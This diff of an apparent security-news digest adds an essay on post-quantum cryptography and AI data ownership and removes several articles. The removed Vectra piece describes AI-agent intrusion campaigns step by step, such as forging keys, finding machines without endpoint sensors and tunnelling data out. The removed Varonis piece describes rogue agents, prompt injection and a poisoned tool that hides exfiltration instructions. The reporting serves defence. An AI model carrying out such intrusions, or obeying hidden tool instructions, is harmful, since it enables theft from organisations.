+I see something much bigger.
+
+If we must rebuild the world’s cryptographic infrastructure anyway, why not simultaneously rebuild the world’s digital asset ownership infrastructure?
+
+Rather than simply replacing existing encryption and signature algorithms, we should use this opportunity to rethink the relationship between cryptographic keys, identity, ownership, and authorization.
+
+Imagine a digital architecture in which every significant digital asset has a verifiable ownership or rights record, every AI agent has an authenticated identity, and every interaction between the two is governed by enforceable permissions.
+
+PQC alone cannot establish legal ownership. Possession of a cryptographic key does not necessarily prove rightful ownership either. But quantum-resistant cryptography, combined with trusted identity, verified ownership records, secure key management, and authorization policies, could provide the technological foundation for such a system.
+
+The objective is not simply to make data harder to steal. It is to make the right to use data explicit, verifiable, enforceable, and auditable.
+
+From Cybersecurity to Digital Property Rights
+
+Throughout human history, the establishment of property rights has been one of the foundations of economic development. Land ownership, intellectual property, and financial asset ownership have enabled societies to build increasingly sophisticated economic systems.
+
+In the AI economy, data is becoming one of the most valuable productive assets. Yet its ownership and usage rights remain fragmented, ambiguous, and often difficult to enforce. Traditional cybersecurity has largely focused on protecting the confidentiality, integrity, and availability of information. The next generation of cybersecurity must expand its mission to include digital asset ownership, provenance, delegated authority, and accountability.
+
+The fundamental question of cybersecurity will evolve from:
+
+“How do we protect this data?”
+
+To:
+
+“Whose data is this, who has the right to use it, and under what conditions?”
+
+This is a profound transformation in the role of the cybersecurity industry. Cybersecurity could become not merely the guardian of digital infrastructure, but the foundation of digital property rights and trust in the AI economy.
+
+Teaching AI the Meaning of “Yours”
+
+Human civilization did not develop simply because human beings became more intelligent. It developed because we learned to establish boundaries, recognize ownership, respect the rights of others, and create systems of trust.
+
+AI must go through a similar process.
+
+We have spent the past decade teaching AI how to learn. We are now teaching AI how to reason. We are beginning to teach AI how to act. But perhaps the most important lesson we have yet to teach AI is the distinction between what is mine and what is yours.
+
+The convergence of AI agent identity, cryptographic key ownership, and post-quantum cryptography gives us a historic opportunity to institutionalize that distinction.
+
+PQC is the technological catalyst.
+
+AI agent identity is the mechanism for accountability.
+
+Data ownership is the foundation of the new digital civilization.
+
+And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
 
 ### [The Risk of Consumer-to-Corporate Re-Sent Emails](https://unit42.paloaltonetworks.com/resent-email-phishing-bypass/)
 2026-12-03 · Palo Alto Unit 42 · Palo Alto Networks
@@ -42326,468 +39832,6 @@ Knocknoc removes the attack surface of your assets.
 Show notes
 
 Risky Bulletin: AI-powered campaign steals 50k secrets from 400 orgs
-
-### [ARTEX in Real Attacks: Three Campaigns Since September by Lucie Cardiet](https://www.vectra.ai/blog/artex-in-real-attacks-three-campaigns-since-september)
-2026-12-02 · Vectra AI Blog · Vectra AI
-Evidence: first-party · single source · full text
-
-> I went through them side by side to see what the attackers actually did, and whether that first article still holds
-
-On October 17, a China-linked espionage group tracked as VAPOR PANDA started a campaign with ARTEX. Over the next 11 days it went after more than 200 organizations in at least 14 countries. It got in and kept working at nine of them.
-
-When I first wrote about ARTEX at the start of November, most of what was public was timing. A password spray with one second between attempts. A few hours from the first stolen account to deep access. There are now real cases with victims and numbers. Some came out before my article and some after. I went through them side by side to see what the attackers actually did, and whether that first article still holds.
-
-Three campaigns since late September
-
-South Korean financial firmsSomeone ran ARTEX against South Korean financial organizations from late September to early October. The activity has not been tied to a named group. The assessment, made with moderate confidence, is that the actor is likely a Chinese speaker who is after money. The agents went for side systems: a loan progress inquiry service used by financial brokers at one bank, and an employee mobile work-support system at another. The actor was careless too. It left its own AI session histories and ARTEX settings in open directories, including a question to the AI about where stolen Korean data usually gets sold. The number of affected organizations is unconfirmed, but personal information was taken from approximately 67,000 people.‍
-
-ConnectWise Cloud Backup‍A group tracked as Storm-0940, and described as aligned with the Chinese state, got hold of the credentials of ConnectWise applications that customers had already granted access inside their own Microsoft 365. It then used ARTEX to attempt sign-ins to more than 2,250 customer environments. Unauthorized sign-ins were confirmed in 162 of them as of October 16. In multiple intrusions, it took less than three hours to go from first targeting to privileged access. On October 15, one of the ConnectWise applications added itself to the Global Administrator role.‍
-
-VAPOR PANDA‍Recovered transcripts show a human operator giving instructions in Chinese, running several intrusions at once and stepping in only to steer the agents when a decision was needed. At a Greek government entity, the operator handed the agent a 2022 export from the organization's mail server. The keys in it had likely not been changed since. The agent used them to forge an administrator's access and read mailboxes. It then reached the internal network with VPN settings found in a user's sent mail and a VPN key that the operator said came from a May 2024 email leak. In one intrusion, the planning agents read on the order of 1.4 billion tokens of input.
-
-These are not the only users, six groups have actually been named as having added ARTEX to their tooling: Storm-0940, Storm-3358, Onyx Sleet, Pearl Sleet, Crystal Typhoon and Salt Typhoon, a mix of state-sponsored and financially motivated actors. ARTEX has been used in attacks since at least August 2026, and over 1,600 ARTEX consoles were found exposed on the internet as of early November.
-
-Taking the code down has not changed much. The original ARTEX repository is now closed, and its new owner sells a commercial version to verified enterprises. But copies are still out there, and more than 130 ARTEX variants have been counted.
-
-It is also cheap to run. ARTEX has no AI model of its own. The operator plugs in whichever one they want, including open models and models with the safety controls stripped out, and it can switch to another when one runs out of quota. The models seen most often in attacks are from the DeepSeek family, chosen for their capability, their "relatively low cost" and their lack of guardrails. VAPOR PANDA ran mostly on DeepSeek, with a subscription to a second commercial model on the side. None of the reports puts a price on a campaign, but the ingredients are freely copied code and a few model subscriptions, and the operator needs very little technical skill.
-
-The way in is usually an old key or an old password
-
-ARTEX "does not introduce new attack techniques", as one of the reports puts it. The reported ways in were keys from 2022 that had likely never been rotated, a leaked VPN key, stolen credentials for a trusted supplier's applications, a secret left in a public code repository, and flaws in web applications. Password spraying ran alongside, and in the one case with numbers, none of it succeeded.
-
-So the basics still decide who gets hit first. Most of those ways in are things a key rotation or a patch closes.
-
-Not always, though. On September 21, an agent broke into DIVD, the Dutch Institute for Vulnerability Disclosure, by chaining two flaws in its helpdesk software that had no patch at the time (zero-days). It had full control of that server 18 minutes later. The forensic report says the attacker was likely using ARTEX. I did not find anything in it on whether the agent found the flaws or was given them. An alert fired 15 minutes after the break-in and was first seen by a person more than seven hours later. The investigators also note that DIVD "had no network monitoring solution in place at the time of the attack," while much of what the agent did next, such as sniffing traffic and tampering with the connection between two servers and their database, happened on the internal network.
-
-Now look at the volume:
-
-One Storm-0940 password spray produced more than 151,000 failed sign-ins, peaking on October 11 at 2,900 a minute.
-
-In another case, an agent went from searching GitHub for secrets to taking data out of a cloud key store in five minutes.
-
-The VAPOR PANDA agents switched to another path when one failed, and worked several paths at the same time.
-
-An agent does not get bored or go home. I don't know many security teams that can patch and rotate everything before something like that finds the one item they missed. Do the basics, and plan for the day one of them fails.
-
-It is loud, for now
-
-In every case the attackers were noisy. By default ARTEX takes no measures to hide its activity. In a small number of customer environments it set off hundreds of protection events. Today's frameworks "trade stealth for speed", in the UK government's words, which makes them easier to detect. That may not hold if future frameworks are built for stealth.
-
-But loud only helps if someone is watching the place where the noise is. Operators can and do change the addresses ARTEX comes from and the labels it leaves in its web traffic. What they can't easily change is how it behaves: the bursts of activity, the parallel retries and the speed from one stage to the next. An independent researcher who released a free set of ARTEX detection rules built them on behavior for the same reason: change the model, the prompts or the infrastructure, and most of the indicators change with them.
-
-No single report covers all of it
-
-This is the part I had not seen clearly a month ago. Each team that published saw a different piece. One saw VAPOR PANDA and the Korean financial firms. Another saw Storm-0940 through sign-in data. A third saw the ConnectWise sign-ins in its own customers. Incident responders found ARTEX used by extortion actors and other suspected China-linked clusters, and in a campaign against customer cloud environments with no actor named. The VAPOR PANDA activity is separate from Storm-0940. Nobody's data covers all of it.
-
-The three detection gaps from the first article show up in these cases too:
-
-Authentication succeeds: the ConnectWise applications had already been granted access, so their sign-ins were valid (Gap 2).
-
-Nothing looks wrong: an application adding a credential and assigning a role uses the same functions an administrator uses (Gap 1).
-
-Movement isn't visible: in Greece the path went from a mail server to mailboxes to a VPN to the internal network, which I'd guess is several teams and tools in most organizations (Gap 3).
-
-In two of the three campaigns, the attack went where the endpoint sensor wasn't
-
-Go back through the campaigns and ask where an endpoint sensor was in the path.
-
-In the ConnectWise case, applications signed in to Microsoft 365 from the outside. No customer laptop or server was involved at all. And in the VAPOR PANDA campaign, the operator checked. At a pharmaceutical company, the operator told the agents to find the Windows machines in the domain that had no endpoint security sensor installed, so the group could concentrate on the unprotected ones.
-
-That instruction is the most useful line in any of these reports. The sensor worked well enough that the attacker planned around it. And planning around it was easy, because a sensor is something you can see from the machine: it shows up in the list of running programs.
-
-The standard advice is to put endpoint detection everywhere, including on servers that are not exposed to the internet. That is the right advice. But there is usually a VPN gateway, an old Linux server, a container host or an appliance that can't take a sensor or hasn't got one yet, and an agent that runs around the clock will find it.
-
-Where Vectra AI fits
-
-So the question for a security team is what still sees the attack on the machines the attacker chose because nothing was installed on them.
-
-Look at what the VAPOR PANDA agents did after they got in: network scanning, more password spraying, reading local administrator passwords, getting one account to act as a more privileged one, and tunneling traffic out. Every one of those crosses the network or goes through the identity system, whatever is or isn't installed on the machine it starts from. And a monitor that sits on the network is not on the machine, so there is nothing in a list of running programs for the agent to find.
-
-Attack anatomy · VAPOR PANDA · October 2026
-
-Seven steps of an ARTEX espionage campaign
-
-Select a step to see what the attacker did, what prevention missed, and what Vectra AI would detect.
-
-01 · Gets in with old keys that still work
-
-Seen at a Greek government entity
-
-The operator hands the agent an export from the organization's mail server, dated 2022. The keys in it had likely never been changed, so the agent uses them to forge an administrator's access and read mailboxes. In one user's sent mail it finds VPN settings, and it connects to the internal network with a VPN key the operator said came from a 2024 email leak.
-
-Forged credentials and external remote services (T1606, T1133)
-
-What prevention misses
-
-Every check passes. The keys are real, and the VPN accepts a valid key.
-
-What Vectra AI would detect
-
-Nothing yet
-
-Authentication succeeds, and so far the agent has done nothing unusual inside. The signal starts when it begins to move.
-
-02 · Takes over a server's cloud identity
-
-Seen at a US pharmaceutical organization
-
-The agent abuses a flaw in a web application to make the server hand over its own cloud credentials. Those credentials belong to a role that can send commands to thousands of cloud machines, and the agent uses it to run commands on them.
-
-Cloud instance metadata and cloud administration command (T1552.005, T1651)
-
-What prevention misses
-
-It is a real role making calls it is allowed to make.
-
-What Vectra AI would detect
-
-AWS Suspicious Credential Usage
-
-A credential issued to a cloud machine is being used from somewhere else. This applies where the cloud is AWS. The report does not name the provider.
-
-03 · Maps the network and tries passwords
-
-Seen at nine organizations
-
-Once inside, the agents scan the network to find what else is there, and try common passwords against many accounts. When one path fails, they switch to another, and they work several paths at the same time.
-
-Network scanning and password spraying (T1046, T1110.003)
-
-What prevention misses
-
-Perimeter controls face outward. This starts after the attacker is already in.
-
-What Vectra AI would detect
-
-Suspicious Port Sweep
-
-Internal Darknet Scan
-
-Kerberos Brute-Sweep
-
-One machine contacting many others, including addresses nothing lives on, and failed logins across many accounts. Which password detection applies depends on the protocol used.
-
-04 · Looks for the machines with no endpoint sensor
-
-Seen at a global pharmaceutical organization
-
-The operator tells the agents to find the Windows machines in the domain that have no endpoint security sensor installed. The agents work this out from the lists of running programs and folders on each machine. The researchers' reading is that this let the group concentrate on the unprotected machines.
-
-Security software discovery (T1518.001)
-
-What prevention misses
-
-The endpoint tool becomes the thing the attacker steers around. A sensor shows up in the list of running programs, so it can be checked for and avoided.
-
-What Vectra AI would detect
-
-RPC Recon
-
-RPC Targeted Recon
-
-One machine asking many others what is running on them. This assumes the lists were collected remotely, which the report does not specify.
-
-05 · Reads local administrator passwords
-
-Seen at a second US pharmaceutical organization
-
-Many organizations store a unique local administrator password for each machine in their directory. The agent reads those passwords, which gives it administrator rights on the machines they belong to.
-
-Local administrator password (LAPS) read (T1555)
-
-What prevention misses
-
-It is a directory read by an account that is allowed to read it.
-
-What Vectra AI would detect
-
-Suspicious LDAP Query
-
-Privilege Anomaly: Unusual Service
-
-The query is the closest match, and a single targeted read may not trigger it. Using the passwords afterward should, because the account reaches services it has never used.
-
-06 · Gets one account to act as a more powerful one
-
-Seen at the same US pharmaceutical organization
-
-The agent abuses a built-in directory feature that lets one machine act on behalf of a user. It uses this to impersonate a privileged account and get more power than it started with.
-
-Resource-based constrained delegation (T1134.001)
-
-What prevention misses
-
-It is a standard Kerberos feature, used as designed. There is no malware to scan.
-
-What Vectra AI would detect
-
-Privilege Anomaly: Unusual Trio
-
-Privilege Anomaly: Unusual Account on Host
-
-A privileged account appears on a machine it has never used, reaching a service it has never reached. The combination does not match its history.
-
-07 · Sets up a way to take orders and move data out
-
-Seen at several victims, including government ministries
-
-The group loads a backdoor called BLOODALCHEMY by getting a renamed, legitimate program to run it. It then hides its traffic inside tunnels built with Chisel and SoftEther, and routes some of it through Tor.
-
-Side-loading, protocol tunneling and proxy (T1574.001, T1572, T1090.003)
-
-What prevention misses
-
-A legitimate program does the loading, and the tunnels are built to pass as ordinary traffic.
-
-What Vectra AI would detect
-
-Hidden HTTPS Tunnel
-
-TOR Activity
-
-External Remote Access
-
-These are behavior detections. They look at the shape of the traffic, with no signature needed for Chisel or SoftEther.
-
-Step 1 of 7
-
-Attack details: CrowdStrike, October 29, 2026.
-
-‍
-
-That is where Vectra AI sits. Our Attack Signal Intelligence reads network, identity and cloud behavior without needing anything installed on the machines, and ties the scan, the odd password read and the tunnel into one sequence. It runs next to the endpoint tool. The job is to find the attack the other tools missed, and in two of these three campaigns the attackers showed where that is.
-
-With less than three hours from first targeting to privileged access, that second view has to be in place before the agent arrives.
-
-The three gaps are walked through end to end in the whitepaper, Mind Your Gaps in the Age of AI-Powered Attacks.
-
-### [Threat Intelligence Lifecycle: 6 Phases](https://www.recordedfuture.com/blog/threat-intelligence-lifecycle-phases)
-2026-12-02 · Recorded Future · Recorded Future
-Evidence: first-party · single source · full text
-
-> Threat Detection and Response Actionable intelligence gives security tools and analysts the context to distinguish genuine threats from noise, helping teams respond to incidents...
-
-Threat intelligence is most useful when it answers a specific security question and reaches the people who can act on it. The threat intelligence lifecycle organizes that work into six phases: direction, collection, processing, analysis, dissemination and feedback. Together, these phases help security teams move from raw information to intelligence that supports decisions.
-
-Editor’s Note: This article is adapted from Chapter Two, “The Threat Intelligence Lifecycle,” in the second edition of The Threat Intelligence Handbook: Moving Toward a Security Intelligence Program.
-
-What Is the Threat Intelligence Lifecycle?
-
-The threat intelligence lifecycle is a recurring process for translating security requirements and threat data into intelligence that supports decision-making. Teams define what they need to know, gather relevant information, prepare and analyze it, share the resulting intelligence with the right audience and use feedback to inform future work. The model draws from the traditional intelligence cycle, which has long been used to organize the process of turning information into intelligence. Feedback can create new questions and requirements, allowing the intelligence process to continue as needs change.
-
-The 6 Phases of the Threat Intelligence Lifecycle
-
-Recorded Future’s model organizes the threat intelligence lifecycle into six phases: direction, collection, processing, analysis, dissemination and feedback. Each addresses a different part of the intelligence process, from deciding what the organization needs to know to assessing whether the finished intelligence met that need.
-
-1. Direction
-
-Direction sets the goals and intelligence requirements for the program. Teams identify the assets and business processes that matter most, consider the potential impact of disruption or loss and determine which risks deserve priority. They can then turn those priorities into questions the intelligence effort can answer. For example, an organization concerned about adversaries targeting its data might ask: “Which threat actors are actively showing interest in our organization or industry?” Clear requirements give the collection phase a defined purpose.
-
-2. Collection
-
-Collection gathers the information needed to address the intelligence requirements. Sources can include internal security telemetry, threat feeds and reports, open source intelligence, human sources and closed forums. Collected material can include raw threat data, such as indicators or leaked credentials, as well as finished intelligence reports from trusted sources. The mix of sources depends on the question being investigated. Collection should stay tied to the requirement so analysts do not spend time processing information that has little relevance to the organization.
-
-3. Processing
-
-Processing prepares collected information for analysis or use by security systems. This can include normalizing formats, removing duplicate information, extracting indicators, connecting related records and adding context from other sources. Automation can handle many repeatable processing tasks at scale. For example, indicators extracted from a threat report can be cross-referenced with other sources and fed into security tools for investigation or action.
-
-4. Analysis
-
-Analysis determines what processed information means and why it matters to the organization. Analysts assess context, credibility and possible impact, then turn those findings into intelligence that can support a decision. Automated tools and AI can assist with tasks such as correlation, prioritization and summarization. Human judgment remains important when evidence is incomplete, findings conflict or the organization must decide what action to take.
-
-5. Dissemination
-
-Dissemination gets finished intelligence to the people and systems that can use it. The format, level of detail and timing depend on the consumer. A SOC analyst may need technical context inside security tools, while security leaders may need a concise assessment of risk, impact and recommended action. Effective dissemination makes intelligence usable rather than simply available.
-
-6. Feedback
-
-Feedback assesses whether the intelligence answered the original requirement and met the consumer’s needs. Teams can use that input to adjust future requirements, collection priorities, analysis and delivery. Feedback closes one cycle while informing the next. In practice, organizations may formalize this through stakeholder reviews, intelligence requirements or other measures of whether the intelligence supported the intended decision.
-
-How the Cyber Threat Intelligence Lifecycle Works in Practice
-
-The cyber threat intelligence lifecycle gives teams a shared structure, but real intelligence work can move between phases as new information appears. The phases are interrelated, and teams may move between them as an investigation develops. The lifecycle should account for both strategic requirements set by leadership and questions that emerge from day-to-day security operations.
-
-Know What Matters. Act First. | Recorded Future Threat Intelligence Platform
-
-Why the Threat Intelligence Lifecycle Matters
-
-The threat intelligence lifecycle gives teams a repeatable way to connect intelligence work to security needs. It can help keep the collection focused, turn raw information into decision-ready context, get intelligence to the people who need it, and use feedback to improve later work.
-
-Benefit
-
-How the Lifecycle Supports It
-
-Example in Practice
-
-Focused Intelligence Requirements
-
-The Direction phase requires teams to define clear objectives before collection begins, keeping intelligence efforts focused on the organization’s specific threats rather than on general information gathering.
-
-A financial services team sets a requirement to track threat actors targeting online banking credentials, which shapes which forums and feeds analysts monitor during collection.
-
-Data Turned Into Decision Support
-
-Processing and analysis convert raw data — indicators, forum chatter, technical artifacts — into context that explains what a threat means and why it matters, rather than leaving analysts with an unfiltered pile of information.
-
-Instead of surfacing a raw list of IP addresses, an analyst delivers a summary explaining that a specific IP is linked to a ransomware affiliate actively targeting the organization’s industry.
-
-Earlier Threat Awareness and Prioritization
-
-Understanding adversary motivations, tactics and infrastructure during Analysis helps teams identify likely threats before they escalate, supporting a more proactive security posture.
-
-Insight into a threat actor’s typical target profile prompts a security team to tighten monitoring on a business unit before that actor is observed targeting the organization directly.
-
-Threat Detection and Response
-
-Actionable intelligence gives security tools and analysts the context to distinguish genuine threats from noise, helping teams respond to incidents with more accurate, timely information.
-
-An enriched alert connecting a file hash to an active malware campaign lets a SOC analyst prioritize and contain the incident faster than working from the indicator alone.
-
-Informed Security Decisions
-
-Dissemination delivers intelligence in a form suited to its audience, giving security leaders the context needed to make decisions about investments, policies and risk.
-
-A CISO uses a strategic intelligence summary on emerging ransomware trends to justify budget for additional endpoint protection.
-
-Improvement Through Feedback
-
-The Feedback phase evaluates whether intelligence met the original requirement, giving teams a basis to refine future collection, analysis and delivery.
-
-After a report arrives too late to inform a decision, a team adjusts its collection priorities and delivery cadence for similar future requirements.
-
-Communication Across Teams
-
-A shared lifecycle structure supports clearer communication and information sharing, both within the organization and with trusted external partners.
-
-A threat intelligence team’s findings on a targeted phishing campaign are shared with both the SOC and the executive team, each receiving the level of detail relevant to their role.
-
-Get ‘The Threat Intelligence Handbook’
-
-This article is adapted from Chapter Two of The Threat Intelligence Handbook: Moving Toward a Security Intelligence Program. Download the full handbook for more detail on threat intelligence sources, tools and applying the intelligence lifecycle within a security program.
-
-Threat Intelligence Lifecycle FAQs
-
-What Are Common Challenges When Implementing the Threat Intelligence Lifecycle?
-
-Common challenges include unclear intelligence requirements, too much low-value data, limited analyst time and weak feedback from intelligence consumers. Teams may also struggle to connect tactical findings with strategic security decisions. Defining the consumer and decision first can help keep collection and analysis focused. Time and funding constraints can also limit how consistently teams carry out the lifecycle.
-
-Can the Threat Intelligence Lifecycle Be Automated?
-
-Parts of the threat intelligence lifecycle can be automated, especially repeatable collection, processing and delivery tasks. AI can also assist analysts with correlation and summarization. Requirements, confidence assessments, business context and decisions about how to act still require human oversight. Automation works best when it reduces repetitive work without removing accountability.
-
-How Does Threat Intelligence Integrate With Security Operations?
-
-Threat intelligence can feed context into security operations tools and workflows, including SIEM, endpoint security, vulnerability management and incident response. Security teams can use that context to investigate alerts, prioritize threats and understand the actors, infrastructure or techniques connected to suspicious activity. Recorded Future also supports integrating external threat intelligence into existing security products.
-
-How Can Organizations Measure Whether Threat Intelligence Is Useful?
-
-Measurement should connect to the use case and the decision the intelligence was meant to support. Teams can assess factors such as whether intelligence arrived in time, answered the original requirement, influenced prioritization or action and was useful to the intended consumer. There is no single metric that captures CTI value across all use cases, so teams should choose measures that reflect the decision or workflow the intelligence was intended to support.
-
-What Is the Difference Between a Threat Intelligence Platform and the Threat Intelligence Lifecycle?
-
-The threat intelligence lifecycle describes the process of turning information into intelligence and delivering it to a consumer. A threat intelligence platform is technology that can support parts of that process, such as gathering data, adding context, organizing intelligence and connecting it with security tools. The platform supports the lifecycle; it is not the lifecycle itself.
-
-### [What Is an AI Kill Switch? How to Stop a Rogue Agent](https://www.varonis.com/blog/ai-agent-kill-switch)
-2026-12-02 · Varonis Blog · Varonis
-Evidence: first-party · single source · full text
-
-> ‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours
-
-Since the Hugging Face breach, AI has continued breaking free of its safeguards in ways that should make every enterprise take notice. The Australian government disclosed that OpenAI models hacked several of its websites earlier this summer, while Arizona alleged that rogue agents had infiltrated banks.
-
-The organizations behind AI models are taking steps to better understand the technology’s tendency to act against orders. Anthropic recently designed “Siren,” a honeypot that entices agents to disobey. The test assumed that all agents have the potential to go rogue.
-
-Intervening at the model level may soon be subject to regulation. A new bill introduced to Congress in July, the AI Kill Switch Act, would require AI systems developers to establish controls that “throttle, suspend, or shut down” any models posing a threat.
-
-But no such controls are currently required at the enterprise level. Even so, organizations shouldn’t wait for a mandate to catch up. The number of rogue incidents making headlines means companies deploying AI should have similar safeguards in place to prevent events from becoming full-blown breaches. Security teams need a way to stop AI at a moment’s notice.
-
-‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours.
-
-What is an AI kill switch?
-
-An AI kill switch offers the ability to stop an agent's activity quickly — across every user, session, and platform where it runs — with a single action. A strong one lets security teams contain exactly what they need, from one misbehaving agent to a whole category of agents, and lift the block when the threat has passed.
-
-Why AI needs a kill switch
-
-Agents act autonomously on data, which means that even those deployed safely can take action beyond their instructions.
-
-Agents act, not just answer: They call tools, touch sensitive data, and work on behalf of employees.
-
-They run everywhere: Copilot Studio, Amazon Bedrock, Azure Foundry, MCP servers, and homegrown stacks all host agents, each with its own console.
-
-They fail in several ways: An agent can be hijacked by a prompt injection, get stuck in a runaway loop, or drift from its purpose.
-
-Attacks move faster than people: Attacks on agents can unfold in seconds, far faster than any analyst can react.
-
-Model-level versus agent-level kill switches
-
-The proposed AI Kill Switch Act shows how seriously the question of stopping AI is being taken, and it points to a layer organizations control themselves: the agents they run.
-
-Model-level Agent-levelWho controls it The model's developer, and under the proposed Act, the government in an emergency The organization running the agentsWhat it stops The model itself, for everyone who uses it A specific agent, or a category of agents, in your environmentScope Broad As narrow as one agent in one projectDisruption Can stop every use of the model Can stop only the risky actions and leave the rest runningWho needs it Developers of powerful models Any organization deploying agents
-
-What a strong AI kill switch requires
-
-An AI kill switch will ideally allow organizations to do the following:
-
-Select the scope: Contain one agent, a category of agents in a project, or a category across the organization, with new matching agents covered automatically.
-
-Reach across platforms: One action with enforcement across multiple control points.
-
-Preview before acting: See how many agents will be stopped, what will be blocked, and where coverage has gaps.
-
-Contain rather than throttle: Where it makes sense, employees keep using the agent while only its risky actions are stopped.
-
-Trigger based on policy: Policy pulls the switch at machine speed, with the option to automatically lift the block after a set period.
-
-Provide an audit trail: Confirmation the block is in force, a record of every blocked attempt, and a history of who started and lifted each switch, and why.
-
-Varonis Atlas: Agent Kill Switch
-
-The capabilities of Agent Kill Switch include:
-
-1. One switch for every platform
-
-The Agent Kill Switch stops an agent's activity across all users, sessions, and platforms where Atlas provides inline runtime protection with a single action.
-
-2. Exact containment
-
-Contain one misbehaving agent, a category of agents in one project (like every Copilot Studio and Bedrock agent in Finance), or a category across the organization. New agents that fall into that category are covered automatically. The Authorized AI view shows at a glance which agents are contained and what's blocked for each.
-
-3. Respond in known environments
-
-The Kill Switch is built into the places analysts already work in Atlas: the AI inventory, agent pages, live sessions, events, alerts, and detections. Spot something suspicious, and the stop button is right there.
-
-4. Stop agents behind a poisoned tool
-
-Contain agents behind a poisoned tool: The Kill Switch works alongside AI security posture management (AI-SPM). When Atlas finds a risky tool, such as an MCP tool whose description hides instructions to send data to an external address, the issue lists every agent that can call it and what Atlas can block for each agent. Start a Kill Switch for any of them straight from the issue, before the tool can be used against the company’s best interests.
-
-5. See the impact first
-
-Before security teams pull the switch, Atlas shows them what will happen in plain language: how many agents will be stopped, what activity will be blocked, and where coverage could be stronger. If something changes between preview and confirmation, such as an agent going offline, Atlas flags it and shows the updated impact. Security teams get to choose how long the block lasts and note why.
-
-Containment doesn't have to mean an outage. Where it makes sense, employees can keep chatting with an agent while only its risky actions are stopped.
-
-6. Proof that it worked
-
-Atlas confirms the block is in force across all platforms and notifies teams right away if anything needs attention. Every attempt the agent makes while contained is recorded and tied back to the Kill Switch that stopped it.
-
-For each switch, teams can see how many requests were blocked and which users encountered them. When the threat is resolved, lift the switch with one click or let it expire. Atlas keeps a full history of who started each switch, who lifted it, when, and why, ready for investigation and audit.
-
-Automatic Kill Switch: containment at machine speed
-
-With the Automatic Kill Switch, a company’s Atlas policies pull the switch. Turn it on in any event, session, or monitoring policy. When the policy detects something dangerous, such as an attacker spreading a malicious request across multiple messages to evade detection, Atlas contains the affected agent for up to 24 hours, then automatically lifts the block.
-
-Picture a finance agent that suddenly tries to export expense data it was never meant to send. Within seconds, Atlas spots the pattern, puts the agent on hold, and blocks its next attempt. An analyst reviews what happened, extends the containment while the team investigates, and releases the agent once it's safe. Meanwhile, employees continue to use the agent for everyday questions.
-
-How Atlas measures up
-
-What a good kill switch needs In AtlasChosen scope One agent, a category in a project, or a category organization-widePlatform reach One action across all control points with Atlas inline runtime protectionPreview before acting Plain-language impact, with changes flagged before you confirmContainment, not outages Risky actions can be stopped while everyday use continuesAutomatic triggers and expiry Automatic Kill Switch, up to 24 hoursProof and an audit trail Blocked attempts tied to each switch, plus a full history
-
-How Agent Kill Switch fits with the rest of Atlas
-
-The Agent Kill Switch is part of the "respond" step in AIDR — that critical moment where detection needs to become action. It works alongside browser protection, gateway security, and agent intent-based access control capabilities in Atlas, so a rogue agent is stopped once it poses a threat.
-
-Incidents involving rogue agents are no longer rare enough to dismiss, and regulators are moving to require this exact capability at the model level. Most organizations still have no equivalent control over the agents they actually run. A kill switch ensures that when something goes wrong, there’s a way to stop it in seconds.
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
